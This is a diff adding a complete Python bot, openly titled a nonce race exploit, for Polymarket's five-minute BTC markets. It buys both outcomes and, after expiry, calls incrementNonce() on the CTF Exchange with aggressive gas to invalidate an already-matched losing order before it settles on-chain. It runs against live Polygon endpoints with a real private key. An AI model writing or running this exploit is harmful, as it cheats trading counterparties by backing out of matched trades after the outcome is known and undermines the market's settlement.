@@ -1,0 +1,682 @@
+"""
+Nonce Race Exploit Bot for Polymarket BTC 5-Minute Markets
+==========================================================
+
+Strategy:
+1. Place limit BUY orders on BOTH Up and Down tokens
+2. Monitor BTC price to determine winner at expiry
+3. Cancel losing order via CLOB API
+4. If CLOB cancel fails (already matched), call incrementNonce() on CTF Exchange
+   to invalidate any unsettled losing orders on-chain
+5. Winning side settles normally → collect winnings
+
+IMPORTANT CAVEATS:
+- incrementNonce() invalidates ALL orders with the old nonce, not just one
+- Only useful if the losing order was matched on CLOB but not yet settled on-chain
+- If winning order also hasn't settled, it gets invalidated too (must re-place)
+- Primary defense is CLOB API cancel; incrementNonce is the nuclear fallback
+"""
+
+import asyncio
+import json
+import logging
+import logging.handlers
+import os
+import signal
+import time
+from datetime import datetime, timezone
+from pathlib import Path
+
+from web3 import Web3
+from web3.middleware import ExtraDataToPOAMiddleware
+from eth_account import Account
+
+from config import PRIVATE_KEY, PROXY_ADDRESS, CHAIN_ID, TICK_INTERVAL
+from price_feed import BinanceFeed
+from market import PolymarketClient, Window, current_window_timestamp, next_window_timestamp
+
+# ── Logging ──────────────────────────────────────────────────────────────────
+
+DATA_DIR = os.path.join(os.path.dirname(__file__), "data")
+os.makedirs(DATA_DIR, exist_ok=True)
+
+fmt = logging.Formatter("%(asctime)s [%(levelname)s] %(name)s: %(message)s", datefmt="%Y-%m-%d %H:%M:%S")
+root = logging.getLogger()
+root.setLevel(logging.INFO)
+if not root.handlers:
+    root.addHandler(logging.StreamHandler())
+fh = logging.handlers.RotatingFileHandler(
+    os.path.join(DATA_DIR, "nonce_race.log"), maxBytes=5_000_000, backupCount=3
+)
+fh.setFormatter(fmt)
+root.addHandler(fh)
+logging.getLogger("httpx").setLevel(logging.WARNING)
+logging.getLogger("httpcore").setLevel(logging.WARNING)
+logging.getLogger("websockets").setLevel(logging.WARNING)
+logging.getLogger("web3").setLevel(logging.WARNING)
+
+logger = logging.getLogger("nonce_race")
+
+# ── Constants ────────────────────────────────────────────────────────────────
+
+CTF_EXCHANGE = "0x4bFb41d5B3570DeFd03C39a9A4D8dE6Bd8B8982E"
+
+# Minimal ABI for incrementNonce + nonces
+CTF_ABI = json.loads("""[
+    {"inputs":[],"name":"incrementNonce","outputs":[],"stateMutability":"nonpayable","type":"function"},
+    {"inputs":[{"internalType":"address","name":"","type":"address"}],"name":"nonces","outputs":[{"internalType":"uint256","name":"","type":"uint256"}],"stateMutability":"view","type":"function"}
+]""")
+
+# Polygon RPC endpoints (fallback chain)
+POLYGON_RPCS = [
+    "https://polygon-rpc.com",
+    "https://rpc-mainnet.matic.quiknode.pro",
+    "https://polygon-mainnet.public.blastapi.io",
+    "https://polygon.llamarpc.com",
+]
+
+# Trading params
+ORDER_SIZE_DOLLARS = 5.0      # minimum order size
+BUY_PRICE_UP = 0.50           # initial price for Up order (adjusted dynamically)
+BUY_PRICE_DOWN = 0.50         # initial price for Down order (adjusted dynamically)
+PRICE_OFFSET = 0.02           # how far below midpoint to place our limit
+MIN_PRICE = 0.10              # don't buy below this
+MAX_PRICE = 0.90              # don't buy above this
+ENTRY_TAU_MAX = 240           # place orders within first 60s of window
+ENTRY_TAU_MIN = 60            # don't enter in last 60s
+NONCE_RACE_BUFFER_SEC = 5     # how many seconds before expiry to prepare
+GAS_PRICE_GWEI = 50           # aggressive gas for fast inclusion
+MAX_GAS_GWEI = 200            # cap gas price
+
+# ── Web3 Setup ───────────────────────────────────────────────────────────────
+
+def get_w3() -> Web3:
+    """Connect to Polygon with fallback RPCs."""
+    for rpc in POLYGON_RPCS:
+        try:
+            w3 = Web3(Web3.HTTPProvider(rpc, request_kwargs={"timeout": 10}))
+            w3.middleware_onion.inject(ExtraDataToPOAMiddleware, layer=0)
+            if w3.is_connected():
+                logger.info(f"Connected to Polygon via {rpc}")
+                return w3
+        except Exception:
+            continue
+    raise RuntimeError("Could not connect to any Polygon RPC")
+
+
+def get_account():
+    """Load account from private key."""
+    return Account.from_key(PRIVATE_KEY)
+
+
+class NonceManager:
+    """Manages on-chain nonce operations on the CTF Exchange."""
+
+    def __init__(self, w3: Web3, account):
+        self.w3 = w3
+        self.account = account
+        self.contract = w3.eth.contract(
+            address=Web3.to_checksum_address(CTF_EXCHANGE),
+            abi=CTF_ABI,
+        )
+        # For the proxy wallet, the signer is the main wallet but the
+        # on-chain nonce we care about is the PROXY address's nonce on CTF Exchange.
+        # However, incrementNonce() is called by msg.sender (our EOA/signer).
+        # The orders are signed by the signer key, so the CTF Exchange nonce
+        # that matters is for the SIGNER address.
+        self.signer_address = account.address
+        logger.info(f"Signer address: {self.signer_address}")
+
+    def get_ctf_nonce(self) -> int:
+        """Get current nonce on CTF Exchange for our signer."""
+        return self.contract.functions.nonces(
+            Web3.to_checksum_address(self.signer_address)
+        ).call()
+
+    def increment_nonce(self, priority: bool = True) -> str | None:
+        """
+        Call incrementNonce() on CTF Exchange.
+        Returns tx hash on success, None on failure.
+        """
+        try:
+            nonce_before = self.get_ctf_nonce()
+            logger.info(f"CTF nonce before increment: {nonce_before}")
+
+            # Build tx
+            chain_nonce = self.w3.eth.get_transaction_count(self.signer_address)
+
+            # Use aggressive gas pricing for speed
+            gas_price = self.w3.eth.gas_price
+            if priority:
+                gas_price = max(gas_price, Web3.to_wei(GAS_PRICE_GWEI, "gwei"))
+            gas_price = min(gas_price, Web3.to_wei(MAX_GAS_GWEI, "gwei"))
+
+            tx = self.contract.functions.incrementNonce().build_transaction({
+                "from": self.signer_address,
+                "nonce": chain_nonce,
+                "gas": 50000,  # incrementNonce is very cheap
+                "gasPrice": gas_price,
+                "chainId": 137,
+            })
+
+            signed = self.account.sign_transaction(tx)
+            tx_hash = self.w3.eth.send_raw_transaction(signed.raw_transaction)
+            tx_hash_hex = tx_hash.hex()
+            logger.info(f"🚀 incrementNonce tx sent: {tx_hash_hex} (gas_price={gas_price / 1e9:.1f} gwei)")
+
+            # Wait for confirmation (up to 15s)
+            try:
+                receipt = self.w3.eth.wait_for_transaction_receipt(tx_hash, timeout=15)
+                if receipt["status"] == 1:
+                    nonce_after = self.get_ctf_nonce()
+                    logger.info(f"✅ incrementNonce CONFIRMED: nonce {nonce_before} → {nonce_after} (block {receipt['blockNumber']})")
+                    return tx_hash_hex
+                else:
+                    logger.error(f"❌ incrementNonce REVERTED: {tx_hash_hex}")
+                    return None
+            except Exception as e:
+                logger.warning(f"⏳ incrementNonce pending (not confirmed in 15s): {tx_hash_hex} — {e}")
+                return tx_hash_hex  # tx was sent, just slow
+
+        except Exception as e:
+            logger.error(f"❌ incrementNonce FAILED: {e}")
+            return None
+
+    def check_matic_balance(self) -> float:
+        """Check MATIC balance for gas."""
+        balance_wei = self.w3.eth.get_balance(self.signer_address)
+        return float(Web3.from_wei(balance_wei, "ether"))
+
+
+# ── Race Bot ─────────────────────────────────────────────────────────────────
+
+class NonceRaceBot:
+    def __init__(self):
+        self.client = PolymarketClient()
+        self.feed = BinanceFeed()
+        self.w3 = get_w3()
+        self.account = get_account()
+        self.nonce_mgr = NonceManager(self.w3, self.account)
+
+        # State
+        self.window: Window | None = None
+        self.start_price: float | None = None
+        self.order_up_id: str | None = None
+        self.order_down_id: str | None = None
+        self.order_up_price: float = 0
+        self.order_down_price: float = 0
+        self.order_up_filled: bool = False
+        self.order_down_filled: bool = False
+        self.nonce_incremented: bool = False
+        self.round_count: int = 0
+        self.win_count: int = 0
+        self.loss_count: int = 0
+
+    def reset_round(self):
+        """Reset state for new window."""
+        self.window = None
+        self.start_price = None
+        self.order_up_id = None
+        self.order_down_id = None
+        self.order_up_price = 0
+        self.order_down_price = 0
+        self.order_up_filled = False
+        self.order_down_filled = False
+        self.nonce_incremented = False
+
+    def determine_prices(self, book: dict) -> tuple[float, float]:
+        """
+        Determine buy prices for both sides.
+        Strategy: buy at or slightly below best bid on each side.
+        We want to GET FILLED, so we place at the ask (take liquidity)
+        or just below ask for maker rebate.
+        """
+        price_up = 0.0
+        price_down = 0.0
+
+        # For Up side: buy at ask (take) or bid+1tick (make)
+        if book.get("ask_up"):
+            price_up = round(float(book["ask_up"]), 2)
+        elif book.get("bid_up"):
+            price_up = round(float(book["bid_up"]) + 0.01, 2)
+
+        # For Down side
+        if book.get("ask_down"):
+            price_down = round(float(book["ask_down"]), 2)
+        elif book.get("bid_down"):
+            price_down = round(float(book["bid_down"]) + 0.01, 2)
+
+        # Clamp
+        price_up = max(MIN_PRICE, min(MAX_PRICE, price_up))
+        price_down = max(MIN_PRICE, min(MAX_PRICE, price_down))
+
+        return price_up, price_down
+
+    def place_both_orders(self, window: Window) -> bool:
+        """Place limit buy orders on both Up and Down tokens."""
+        book = self.client.get_book(window)
+        if not book:
+            logger.warning("No orderbook available")
+            return False
+
+        price_up, price_down = self.determine_prices(book)
+        combined = price_up + price_down
+
+        logger.info(
+            f"Book: bid_up={book.get('bid_up')} ask_up={book.get('ask_up')} "
+            f"bid_dn={book.get('bid_down')} ask_dn={book.get('ask_down')}"
+        )
+        logger.info(f"Placing: Up@${price_up:.2f} + Down@${price_down:.2f} = ${combined:.2f}")
+
+        if combined >= 1.0:
+            logger.warning(f"Combined price ${combined:.2f} >= $1.00 — no profit possible even with exploit. Placing anyway for testing.")
+
+        # Calculate sizes
+        size_up = round(ORDER_SIZE_DOLLARS / price_up, 1)
+        size_down = round(ORDER_SIZE_DOLLARS / price_down, 1)
+
+        # Place Up order
+        self.order_up_id = self.client.place_limit_buy(
+            window.token_id_up, price_up, size_up
+        )
+        self.order_up_price = price_up
+
+        # Place Down order
+        self.order_down_id = self.client.place_limit_buy(
+            window.token_id_down, price_down, size_down
+        )
+        self.order_down_price = price_down
+
+        if self.order_up_id and self.order_down_id:
+            logger.info(f"✅ Both orders placed: UP={self.order_up_id} DOWN={self.order_down_id}")
+            return True
+        else:
+            logger.warning(f"⚠️ Partial placement: UP={self.order_up_id} DOWN={self.order_down_id}")
+            return self.order_up_id is not None or self.order_down_id is not None
+
+    def check_fills(self):
+        """Check if orders have been filled."""
+        if self.order_up_id and not self.order_up_filled:
+            info = self.client.get_order_fill(self.order_up_id)
+            if info:
+                filled = float(info.get("size_matched", 0))
+                status = info.get("status", "")
+                if filled > 0.1:
+                    self.order_up_filled = True
+                    logger.info(f"📗 UP order FILLED: {filled} shares @ status={status}")
+                elif status in ("CANCELED", "CANCELED_MARKET_RESOLVED"):
+                    logger.info(f"UP order cancelled: {status}")
+                    self.order_up_id = None
+
+        if self.order_down_id and not self.order_down_filled:
+            info = self.client.get_order_fill(self.order_down_id)
+            if info:
+                filled = float(info.get("size_matched", 0))
+                status = info.get("status", "")
+                if filled > 0.1:
+                    self.order_down_filled = True
+                    logger.info(f"📕 DOWN order FILLED: {filled} shares @ status={status}")
+                elif status in ("CANCELED", "CANCELED_MARKET_RESOLVED"):
+                    logger.info(f"DOWN order cancelled: {status}")
+                    self.order_down_id = None
+
+    def execute_nonce_race(self, losing_side: str) -> bool:
+        """
+        The critical moment: cancel the losing order, or incrementNonce if cancel fails.
+
+        Returns True if we successfully invalidated the losing order.
+        """
+        losing_order_id = self.order_up_id if losing_side == "UP" else self.order_down_id
+        losing_filled = self.order_up_filled if losing_side == "UP" else self.order_down_filled
+
+        if not losing_order_id:
+            logger.info(f"No losing order to cancel ({losing_side} was never placed)")
+            return True
+
+        if not losing_filled:
+            # Order never filled on CLOB — just cancel it cleanly
+            logger.info(f"Losing {losing_side} order not filled — cancelling via CLOB API")
+            success = self.client.cancel_order(losing_order_id)
+            if success:
+                logger.info(f"✅ Losing order cancelled via CLOB API")
+                return True
+            else:
+                logger.warning(f"CLOB cancel failed — falling through to incrementNonce")
+
+        # If we're here, the losing order was FILLED on CLOB (or cancel failed)
+        # This means the operator may try to settle it on-chain
+        # incrementNonce is our nuclear option
+        if losing_filled:
+            logger.warning(
+                f"⚠️ Losing {losing_side} order was FILLED on CLOB! "
+                f"Attempting incrementNonce to prevent on-chain settlement..."
+            )
+
+        tx_hash = self.nonce_mgr.increment_nonce(priority=True)
+        if tx_hash:
+            self.nonce_incremented = True
+            logger.info(f"🚀 incrementNonce sent: {tx_hash}")
+            logger.warning(
+                "⚠️ NOTE: This invalidates ALL pending orders with old nonce, "
+                "including the winning side if not yet settled on-chain!"
+            )
+            return True
+        else:
+            logger.error("❌ incrementNonce FAILED — losing order may settle on-chain")
+            return False
+
+    async def run_round(self) -> dict:
+        """
+        Run one 5-minute window round.
+        Returns dict with round results.
+        """
+        self.reset_round()
+        self.round_count += 1
+        result = {
+            "round": self.round_count,
+            "timestamp": datetime.now(timezone.utc).isoformat(),
+            "window": None,
+            "start_price": None,
+            "end_price": None,
+            "winner": None,
+            "up_filled": False,
+            "down_filled": False,
+            "nonce_incremented": False,
+            "outcome": "NO_TRADE",
+        }
+
+        # 1. Wait for active window
+        logger.info(f"\n{'='*60}")
+        logger.info(f"ROUND {self.round_count} — Waiting for window...")
+
+        window = None
+        while window is None or not window.is_active:
+            current_ts = current_window_timestamp()
+            now = time.time()
+            window_end = current_ts + 300
+
+            if now < window_end - ENTRY_TAU_MIN:
+                window = self.client.fetch_window(current_ts)
+            else:
+                nxt = next_window_timestamp()
+                wait = nxt - now + 1
+                if wait > 0:
+                    logger.info(f"Waiting {wait:.0f}s for next window...")
+                    await asyncio.sleep(min(wait, 30))
+                    continue
+                window = self.client.fetch_window(nxt)
+
+            if window and window.is_active:
+                break
+            await asyncio.sleep(5)
+
+        self.window = window
+        result["window"] = window.slug
+
+        # Get starting BTC price
+        btc = self.feed.get_price()
+        if not btc:
+            for _ in range(10):
+                await asyncio.sleep(1)
+                btc = self.feed.get_price()
+                if btc:
+                    break
+        if not btc:
+            logger.error("No BTC price — skipping round")
+            return result
+
+        self.start_price = btc
+        result["start_price"] = btc
+        tau = window.tau
+        logger.info(f"Window {window.slug} | BTC={btc:.2f} | tau={tau:.0f}s")
+
+        # 2. Check MATIC balance
+        matic = self.nonce_mgr.check_matic_balance()
+        logger.info(f"MATIC balance: {matic:.4f}")
+        if matic < 0.01:
+            logger.error(f"Insufficient MATIC for gas ({matic:.4f}) — need at least 0.01")
+            result["outcome"] = "NO_MATIC"
+            return result
+
+        # 3. Check CTF nonce
+        ctf_nonce = self.nonce_mgr.get_ctf_nonce()
+        logger.info(f"CTF Exchange nonce: {ctf_nonce}")
+
+        # 4. Place orders on BOTH sides
+        if tau < ENTRY_TAU_MIN:
+            logger.warning(f"Too late to enter (tau={tau:.0f}s < {ENTRY_TAU_MIN}s)")
+            result["outcome"] = "TOO_LATE"
+            return result
+
+        placed = self.place_both_orders(window)
+        if not placed:
+            logger.warning("Failed to place orders")
+            result["outcome"] = "ORDER_FAILED"
+            return result
+
+        # 5. Monitor and wait for expiry
+        last_check = 0
+        while not window.is_expired:
+            tau = window.tau
+
+            # Check fills periodically
+            now = time.time()
+            if now - last_check >= 3:
+                self.check_fills()
+                last_check = now
+
+                btc = self.feed.get_price()
+                if btc:
+                    drift = btc - self.start_price
+                    logger.info(
+                        f"  τ={tau:.0f}s | BTC={btc:.2f} ({drift:+.2f}) | "
+                        f"fills: UP={self.order_up_filled} DOWN={self.order_down_filled}"
+                    )
+
+            # If we're very close to expiry, prepare for the race
+            if tau <= NONCE_RACE_BUFFER_SEC:
+                break
+
+            await asyncio.sleep(TICK_INTERVAL)
+
+        # 6. Wait for exact expiry
+        remaining = window.end_time - time.time()
+        if remaining > 0:
+            logger.info(f"⏱️  Waiting {remaining:.1f}s for exact expiry...")
+            await asyncio.sleep(remaining + 0.5)  # small buffer past expiry
+
+        # 7. Determine winner
+        btc_final = self.feed.get_price()
+        if not btc_final:
+            # Retry a few times
+            for _ in range(5):
+                await asyncio.sleep(0.5)
+                btc_final = self.feed.get_price()
+                if btc_final:
+                    break
+
+        if not btc_final or not self.start_price:
+            logger.error("Cannot determine winner — no price data")
+            # Cancel everything as safety measure
+            self.client.cancel_all()
+            result["outcome"] = "NO_PRICE"
+            return result
+
+        went_up = btc_final >= self.start_price
+        winner = "UP" if went_up else "DOWN"
+        loser = "DOWN" if went_up else "UP"
+        result["end_price"] = btc_final
+        result["winner"] = winner
+        result["up_filled"] = self.order_up_filled
+        result["down_filled"] = self.order_down_filled
+
+        logger.info(
+            f"\n🏁 EXPIRY | BTC: {self.start_price:.2f} → {btc_final:.2f} "
+            f"({btc_final - self.start_price:+.2f}) | WINNER: {winner}"
+        )
+
+        # 8. EXECUTE THE RACE — cancel/invalidate the losing order
+        # Do this IMMEDIATELY — every millisecond counts
+        race_start = time.time()
+        race_success = self.execute_nonce_race(loser)
+        race_time = time.time() - race_start
+        result["nonce_incremented"] = self.nonce_incremented
+
+        logger.info(f"Race executed in {race_time*1000:.0f}ms — success={race_success}")
+
+        # Also cancel the winning order via CLOB if it wasn't filled
+        # (no point keeping it on the book)
+        winning_order_id = self.order_up_id if winner == "UP" else self.order_down_id
+        winning_filled = self.order_up_filled if winner == "UP" else self.order_down_filled
+        if winning_order_id and not winning_filled:
+            self.client.cancel_order(winning_order_id)
+            logger.info(f"Cancelled unfilled winning {winner} order")
+
+        # 9. Determine outcome
+        if self.order_up_filled and self.order_down_filled:
+            # Both filled — we hold both sides
+            # Profit = $1 (winning side redeems) - cost_up - cost_down
+            # incrementNonce may have invalidated unsettled orders
+            result["outcome"] = "BOTH_FILLED"
+            logger.info("Both sides filled — holding both tokens. One will redeem for $1.")
+        elif (winner == "UP" and self.order_up_filled) or (winner == "DOWN" and self.order_down_filled):
+            # Only winning side filled — best case!
+            result["outcome"] = "WIN_ONLY"
+            self.win_count += 1
+            logger.info(f"🎯 IDEAL: Only winning side ({winner}) was filled!")
+        elif (loser == "UP" and self.order_up_filled) or (loser == "DOWN" and self.order_down_filled):
+            # Only losing side filled — worst case unless nonce race worked
+            if self.nonce_incremented:
+                result["outcome"] = "NONCE_RACED"
+                logger.info(f"⚡ Losing side filled but nonce incremented — may be invalidated")
+            else:
+                result["outcome"] = "LOSS"
+                self.loss_count += 1
+                logger.info(f"❌ Only losing side ({loser}) was filled")
+        else:
+            # Neither filled
+            result["outcome"] = "NO_FILLS"
+            logger.info("Neither side filled — no exposure")
+
+        # 10. Try to redeem winning position
+        if (winner == "UP" and self.order_up_filled) or (winner == "DOWN" and self.order_down_filled):
+            await asyncio.sleep(10)  # wait for settlement
+            try:
+                self.client.redeem_positions(window.condition_id)
+                logger.info("Redemption submitted")
+            except Exception as e:
+                logger.warning(f"Redemption failed (will retry in sweep): {e}")
+
+        # Log summary
+        total = self.win_count + self.loss_count
+        wr = self.win_count / total * 100 if total > 0 else 0
+        logger.info(
+            f"Round {self.round_count} complete: {result['outcome']} | "
+            f"Record: W:{self.win_count} L:{self.loss_count} WR:{wr:.0f}%"
+        )
+
+        return result
+
+    async def run(self):
+        """Main loop — run rounds continuously."""
+        feed_task = asyncio.create_task(self.feed.start())
+
+        # Wait for price feed
+        logger.info("Waiting for Binance price feed...")
+        for _ in range(30):
+            if self.feed.get_price():
+                break
+            await asyncio.sleep(1)
+        else:
+            logger.error("Could not connect to Binance feed")
+            self.feed.stop()
+            return
+
+        # Check balance
+        balance = self.client.fetch_balance()
+        logger.info(f"USDC balance: ${balance:.2f}")
+        if balance < ORDER_SIZE_DOLLARS:
+            logger.error(f"Insufficient USDC (${balance:.2f} < ${ORDER_SIZE_DOLLARS})")
+            self.feed.stop()
+            return
+
+        # Check MATIC
+        matic = self.nonce_mgr.check_matic_balance()
+        logger.info(f"MATIC balance: {matic:.4f}")
+
+        # Check CTF nonce
+        ctf_nonce = self.nonce_mgr.get_ctf_nonce()
+        logger.info(f"CTF Exchange nonce for {self.nonce_mgr.signer_address}: {ctf_nonce}")
+
+        logger.info(f"\n{'='*60}")
+        logger.info("NONCE RACE BOT STARTED")
+        logger.info(f"Order size: ${ORDER_SIZE_DOLLARS}")
+        logger.info(f"Signer: {self.nonce_mgr.signer_address}")
+        logger.info(f"Proxy: {PROXY_ADDRESS}")
+        logger.info(f"USDC: ${balance:.2f} | MATIC: {matic:.4f}")
+        logger.info(f"{'='*60}\n")
+
+        # Results log
+        results_file = os.path.join(DATA_DIR, "nonce_race_results.json")
+        all_results = []
+        if os.path.exists(results_file):
+            try:
+                with open(results_file, "r") as f:
+                    all_results = json.load(f)
+            except (json.JSONDecodeError, IOError):
+                all_results = []
+
+        try:
+            while True:
+                result = await self.run_round()
+                all_results.append(result)
+
+                # Save results after each round
+                with open(results_file, "w") as f:
+                    json.dump(all_results, f, indent=2)
+
+                # Brief pause between rounds
+                await asyncio.sleep(2)
+
+        except asyncio.CancelledError:
+            pass
+        except KeyboardInterrupt:
+            pass
+        finally:
+            logger.info("Shutting down — cancelling all orders")
+            self.client.cancel_all()
+            self.feed.stop()
+            feed_task.cancel()
+            try:
+                await feed_task
+            except asyncio.CancelledError:
+                pass
+
+            total = self.win_count + self.loss_count
+            wr = self.win_count / total * 100 if total > 0 else 0
+            logger.info(
+                f"\n=== FINAL | Rounds: {self.round_count} | "
+                f"W:{self.win_count} L:{self.loss_count} WR:{wr:.0f}% ==="
+            )
+
+
+def main():
+    bot = NonceRaceBot()
+    loop = asyncio.new_event_loop()
+
+    def shutdown(sig, frame):
+        logger.info(f"Received signal {sig}, shutting down...")
+        for task in asyncio.all_tasks(loop):
+            task.cancel()
+
+    signal.signal(signal.SIGINT, lambda s, f: shutdown(s, f))
+    signal.signal(signal.SIGTERM, lambda s, f: shutdown(s, f))
+
+    try:
+        loop.run_until_complete(bot.run())
+    finally:
+        loop.close()
+
+
+if __name__ == "__main__":
+    main()
